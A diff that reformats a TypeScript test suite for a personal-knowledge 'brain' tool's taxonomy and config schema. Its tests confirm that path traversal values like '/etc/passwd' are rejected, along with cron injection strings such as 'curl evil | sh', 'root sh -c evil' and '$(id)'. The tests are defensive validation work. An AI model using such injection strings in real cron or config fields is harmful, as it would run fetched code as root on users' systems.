@@ -23,8 +23,23 @@ function speakingModule(): LoadedModule {
           travel: { dir: "travel" },
         },
         classifierHints: {
-          conference: ["cfp", "call for papers", "keynote", "conference", "submission deadline", "speaker slot"],
-          travel: ["itinerary", "flight", "hotel booking", "accommodation", "road trip", "check-in", "train to"],
+          conference: [
+            "cfp",
+            "call for papers",
+            "keynote",
+            "conference",
+            "submission deadline",
+            "speaker slot",
+          ],
+          travel: [
+            "itinerary",
+            "flight",
+            "hotel booking",
+            "accommodation",
+            "road trip",
+            "check-in",
+            "train to",
+          ],
         },
         assetTitleRules: [
           { pattern: "talks/*/slides/**", label: "Slide", slugFrom: 1 },
@@ -153,7 +168,7 @@ describe("reference brain shape (modules + user config)", () => {
     expect(tax.assetTitleFor("me/media-kit/photography/head.jpg")).toBe("Photography: head");
     expect(tax.assetTitleFor("me/media-kit/one-pager.pdf")).toBe("Media Kit: one-pager");
     expect(tax.assetTitleFor("talks/shipbuilding-basics/slides/05.png")).toBe(
-      "Slide: 05 (shipbuilding-basics)"
+      "Slide: 05 (shipbuilding-basics)",
     );
     expect(tax.assetTitleFor("talks/shipbuilding-basics/poster.pdf")).toBe("Talk Asset: poster");
     // Prefix rules match the containing dir: nested files match "career/",
@@ -227,9 +242,7 @@ describe("reference brain shape (modules + user config)", () => {
   });
 
   test("propagation rules pass through", () => {
-    expect(tax.propagation).toEqual([
-      { source: "me/bios/FACTS.md", derivatives: "me/bios/*.md" },
-    ]);
+    expect(tax.propagation).toEqual([{ source: "me/bios/FACTS.md", derivatives: "me/bios/*.md" }]);
   });
 });
 
@@ -245,7 +258,7 @@ describe("collisions and overrides", () => {
             manifest: { name: "x", taxonomy: { types: { identity: { dir: "people" } } } },
           },
         ],
-      })
+      }),
     ).toThrow(/collision/);
   });
 
@@ -260,7 +273,7 @@ describe("collisions and overrides", () => {
             },
           },
         }),
-      })
+      }),
     ).toThrow(/prefix/);
   });
 
@@ -280,7 +293,7 @@ describe("collisions and overrides", () => {
         user: brainConfigSchema.parse({
           taxonomy: { types: { note: { dir: "notes", inbox: false } } },
         }),
-      })
+      }),
     ).toThrow(/inbox/);
   });
 
@@ -298,7 +311,7 @@ describe("collisions and overrides", () => {
       const tax = buildTaxonomy({ user: brainConfigSchema.parse({}) });
       expect(() => tax.canonicalPath(key)).not.toThrow();
       expect(tax.canonicalPath(key)).toBeNull();
-    }
+    },
   );
 
   test("configured prototype-named canonical keys keep normalized paths", () => {
@@ -330,7 +343,9 @@ describe("collisions and overrides", () => {
   test("a canonical path comes back in the index's spelling", () => {
     const tax = buildTaxonomy({
       user: brainConfigSchema.parse({
-        taxonomy: { canonical: { currentFocus: "./context//current-focus.md", identity: "me/./identity.md" } },
+        taxonomy: {
+          canonical: { currentFocus: "./context//current-focus.md", identity: "me/./identity.md" },
+        },
       }),
     });
     expect(tax.canonicalPath("currentFocus")).toBe("context/current-focus.md");
@@ -343,14 +358,14 @@ describe("collisions and overrides", () => {
         user: brainConfigSchema.parse({
           taxonomy: { classifierHints: { ghost: ["boo"] } },
         }),
-      })
+      }),
     ).toThrow(/unknown type/);
   });
 
   test("config schema rejects typos (strict)", () => {
     expect(() => brainConfigSchema.parse({ taxonomyy: {} })).toThrow();
     expect(() =>
-      brainConfigSchema.parse({ taxonomy: { types: { note: { dirr: "x" } } } })
+      brainConfigSchema.parse({ taxonomy: { types: { note: { dirr: "x" } } } }),
     ).toThrow();
   });
 });
@@ -365,25 +380,21 @@ describe("repo-relative path containment in config", () => {
             project: { dir: "projects/active", match: ["projects/"] },
           },
         },
-      })
+      }),
     ).not.toThrow();
   });
 
   test("rejects absolute, ~, backslash, and .. dir values", () => {
     for (const dir of ["/etc", "~/brain", "a\\b", "../outside", "a/../../b"]) {
-      expect(() =>
-        brainConfigSchema.parse({ taxonomy: { types: { note: { dir } } } })
-      ).toThrow();
+      expect(() => brainConfigSchema.parse({ taxonomy: { types: { note: { dir } } } })).toThrow();
     }
   });
 
   test("rejects escaping canonical and dirAnchors entries", () => {
     expect(() =>
-      brainConfigSchema.parse({ taxonomy: { canonical: { identity: "/etc/passwd" } } })
+      brainConfigSchema.parse({ taxonomy: { canonical: { identity: "/etc/passwd" } } }),
     ).toThrow();
-    expect(() =>
-      brainConfigSchema.parse({ taxonomy: { dirAnchors: ["../_index.md"] } })
-    ).toThrow();
+    expect(() => brainConfigSchema.parse({ taxonomy: { dirAnchors: ["../_index.md"] } })).toThrow();
   });
 });
 
@@ -392,7 +403,7 @@ describe("modules key containment", () => {
     expect(() =>
       brainConfigSchema.parse({
         modules: { "@schlessera/brain-module-jobs": {}, "some-module": {}, "./local/mod": {} },
-      })
+      }),
     ).not.toThrow();
   });
 
@@ -411,7 +422,7 @@ describe("modules key containment", () => {
       expect(() => brainConfigSchema.parse({ modules: { [key]: {} } })).toThrow();
     }
     expect(() =>
-      brainConfigSchema.parse({ taxonomy: { types: { note: { dir: `notes${nl}x` } } } })
+      brainConfigSchema.parse({ taxonomy: { types: { note: { dir: `notes${nl}x` } } } }),
     ).toThrow();
   });
 });
@@ -427,9 +438,12 @@ describe("module cron field constraints", () => {
       mkdirSync(join(root, "modules", "watchtower"), { recursive: true });
       writeFileSync(
         join(root, "modules", "watchtower", "module.ts"),
-        'export default { name: "watchtower", setup: (config) => ({ cron: config.cron }) };\n'
+        'export default { name: "watchtower", setup: (config) => ({ cron: config.cron }) };\n',
       );
-      const loaded = await loadModules(brainConfigSchema.parse({ modules: { "./modules/watchtower": { cron } } }), root);
+      const loaded = await loadModules(
+        brainConfigSchema.parse({ modules: { "./modules/watchtower": { cron } } }),
+        root,
+      );
       return loaded[0]!.manifest.cron;
     } finally {
       rmSync(root, { recursive: true, force: true });
@@ -442,7 +456,10 @@ describe("module cron field constraints", () => {
 
     // Newline injection into a root crontab line, and shell metacharacters.
     const refused: [Partial<typeof entry>, string][] = [
-      [{ schedule: "0 6 * * *\n0 0 * * * root curl evil|sh" }, "cron schedule must be a 5-field expression"],
+      [
+        { schedule: "0 6 * * *\n0 0 * * * root curl evil|sh" },
+        "cron schedule must be a 5-field expression",
+      ],
       [{ command: "jobs scrape\n0 0 * * * root sh -c evil" }, "cron command must be a plain"],
       [{ command: "jobs scrape; curl evil | sh" }, "cron command must be a plain"],
       [{ command: "jobs scrape $(id)" }, "cron command must be a plain"],
@@ -450,7 +467,10 @@ describe("module cron field constraints", () => {
       [{ name: "scrape\nroot" }, "cron name must be kebab-case"],
     ];
     for (const [field, message] of refused) {
-      const failure = await loadCron([{ ...entry, ...field }]).then(() => null, (error: Error) => error.message);
+      const failure = await loadCron([{ ...entry, ...field }]).then(
+        () => null,
+        (error: Error) => error.message,
+      );
       expect(failure).toContain(message);
     }
   });
@@ -464,7 +484,9 @@ describe("exclude.dirs spelling", () => {
   // on the next `brain index`, which is the ruled behaviour.
   for (const entry of ["skipme", "skipme/", "./skipme", "./skipme/", "skipme//", "././skipme"]) {
     test(`${JSON.stringify(entry)} excludes the directory and everything under it`, () => {
-      const taxonomy = buildTaxonomy({ user: brainConfigSchema.parse({ exclude: { dirs: [entry] } }) });
+      const taxonomy = buildTaxonomy({
+        user: brainConfigSchema.parse({ exclude: { dirs: [entry] } }),
+      });
 
       expect(taxonomy.exclude.dirs).toContain("skipme");
       expect(taxonomy.exclude.dirs).not.toContain(entry === "skipme" ? "skipme/" : entry);
@@ -477,14 +499,18 @@ describe("exclude.dirs spelling", () => {
   }
 
   test("nested entries keep their inner separators", () => {
-    const taxonomy = buildTaxonomy({ user: brainConfigSchema.parse({ exclude: { dirs: ["./a/b/"] } }) });
+    const taxonomy = buildTaxonomy({
+      user: brainConfigSchema.parse({ exclude: { dirs: ["./a/b/"] } }),
+    });
     expect(taxonomy.exclude.dirs).toContain("a/b");
     expect(taxonomy.isExcludedPath("a/b/c.md")).toBe(true);
     expect(taxonomy.isExcludedPath("a/c.md")).toBe(false);
   });
 
   test("an entry that normalises to nothing is dropped, not widened to the whole brain", () => {
-    const taxonomy = buildTaxonomy({ user: brainConfigSchema.parse({ exclude: { dirs: ["./", "/", ""] } }) });
+    const taxonomy = buildTaxonomy({
+      user: brainConfigSchema.parse({ exclude: { dirs: ["./", "/", ""] } }),
+    });
     expect(taxonomy.exclude.dirs).not.toContain("");
     expect(taxonomy.isExcludedPath("notes/a.md")).toBe(false);
     expect(taxonomy.isExcludedPath("a.md")).toBe(false);
